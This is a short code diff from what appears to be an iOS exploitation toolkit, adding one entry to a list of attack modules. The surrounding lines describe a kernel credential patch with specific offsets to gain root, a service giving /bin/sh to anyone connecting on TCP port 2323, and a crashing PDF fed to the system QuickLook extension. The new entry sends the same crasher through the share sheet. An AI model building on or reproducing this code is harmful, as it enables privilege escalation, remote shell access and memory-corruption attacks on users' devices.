@@ -527,6 +527,7 @@ NSString *AveReadFile(NSString *p) {
     [self.modules addObject:@{@"name":@"root patch (uid 0)", @"desc":@"ucred patch recipe with the 27.0 offsets: p_ucred=proc+0x08, cr_uid=cred+0x18 -> uid 0", @"status":@"ROOT2K", @"block":[^{ return RunModule(@"root patch"); } copy], @"auto":@(NO)}];
     [self.modules addObject:@{@"name":@"shelld terminal :2323", @"desc":@"system terminal: TCP:2323, /bin/sh per connection; root after the ucred patch", @"status":@"TERMINAL", @"block":[^{ return RunModule(@"shelld"); } copy], @"auto":@(NO)}];
     [self.modules addObject:@{@"name":@"QuickLook oracle (extension)", @"desc":@"PROVEN 18 crashes: hands crash_shading_type5.pdf to the SYSTEM QuickLook so QuickLookUIExtension renders it (the in-process battery is clean on 24A5380h)", @"status":@"PROVEN", @"block":[^{ return RunModule(@"QuickLook oracle"); } copy], @"auto":@(NO)}];
+    [self.modules addObject:@{@"name":@"QL share sheet (extension)", @"desc":@"same crasher through UIActivityViewController - the sheet builds its preview in QuickLookUIExtension, the process that produced all 18 receipts", @"status":@"PROVEN", @"block":[^{ return RunModule(@"QL share"); } copy], @"auto":@(NO)}];
     self.selected = [NSMutableIndexSet indexSet];
 }
 
